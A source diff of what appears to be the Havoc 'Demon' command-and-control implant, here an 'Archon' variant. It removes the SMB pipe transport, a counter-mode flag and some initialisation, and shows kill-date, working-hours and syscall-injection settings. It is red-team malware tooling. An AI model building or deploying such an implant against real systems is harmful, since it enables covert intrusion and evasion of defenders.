@@ -397,18 +397,14 @@ VOID DemonMetaData( PPACKAGE* MetaData, BOOL Header )
     PackageAddInt64( *MetaData, Instance->Config.Transport.KillDate );
     PackageAddInt32( *MetaData, Instance->Config.Transport.WorkingHours );
 
-    /* Archon extension flags (u32, big-endian).  Setting MONOTONIC_CTR
-     * tells the teamserver that Archon uses a persistent CTR offset across
-     * packets instead of resetting to block 0 on every transmission.
-     * The teamserver will register this agent with legacy_ctr = false.
+    /* Archon extension flags (u32, big-endian).
      *
      * ARCHON_BODY_BE declares that the inner command payload (the bytes after
      * the top-level command/request id) is big-endian, matching Demon's C
      * PackageAddInt32()/PackageAddInt64().  Without it the teamserver cannot
      * tell an ECDH Archon agent from Phantom/Specter, which are little-endian.
      * It also serves as the Archon family marker for session listing. */
-    PackageAddInt32( *MetaData, DEMON_INITIALIZE_EXT_MONOTONIC_CTR |
-                                 DEMON_INITIALIZE_EXT_ARCHON_BODY_BE );
+    PackageAddInt32( *MetaData, DEMON_INITIALIZE_EXT_ARCHON_BODY_BE );
 
     INIT_LOG( "DemonMetaData: metadata collected" );
 
@@ -445,9 +441,6 @@ VOID DemonInit( PVOID ModuleInst, PKAYN_ARGS KArgs )
     PUTS( "TRANSPORT_HTTP" )
 #endif
 
-#ifdef TRANSPORT_SMB
-    PUTS( "TRANSPORT_SMB" )
-#endif
 
 
     /* resolve ntdll.dll functions */
@@ -734,12 +727,9 @@ VOID DemonInit( PVOID ModuleInst, PKAYN_ARGS KArgs )
     Instance->Tokens.Impersonate = FALSE;
     Instance->Jobs               = NULL;
     Instance->Downloads          = NULL;
-    Instance->Sockets            = NULL;
-    Instance->HwBpEngine         = NULL;
     Instance->Packages           = NULL;
 
     /* Global Objects */
-    Instance->Dotnet = NULL;
 
     /* if cfg is enforced (and if sleep obf is enabled)
      * add every address we're going to use to the Cfg address list
@@ -1001,25 +991,6 @@ VOID DemonConfig()
 
 #endif
 
-#ifdef TRANSPORT_SMB
-
-    Buffer = ParserGetBytes( &Parser, &Length );
-    Instance->Config.Transport.Name = Instance->Win32.LocalAlloc( LPTR, Length );
-    MemCopy( Instance->Config.Transport.Name, Buffer, Length );
-
-    PRINTF( "[CONFIG] PipeName: %ls\n", Instance->Config.Transport.Name );
-
-    Instance->Config.Transport.KillDate = ParserGetInt64( &Parser );
-    PRINTF( "KillDate: %d\n", Instance->Config.Transport.KillDate )
-    // check if the kill date has already passed
-    if ( Instance->Config.Transport.KillDate && GetSystemFileTime() >= Instance->Config.Transport.KillDate )
-    {
-        // refuse to run
-        // TODO: exit process?
-        Instance->Win32.RtlExitUserThread(0);
-    }
-    Instance->Config.Transport.WorkingHours = ParserGetInt32( &Parser );
-#endif
 
     Instance->Config.Implant.ThreadStartAddr = Instance->Win32.LdrLoadDll + 0x12; /* TODO: default -> change that or make it optional via builder or profile */
     Instance->Config.Inject.Technique        = INJECTION_TECHNIQUE_SYSCALL;
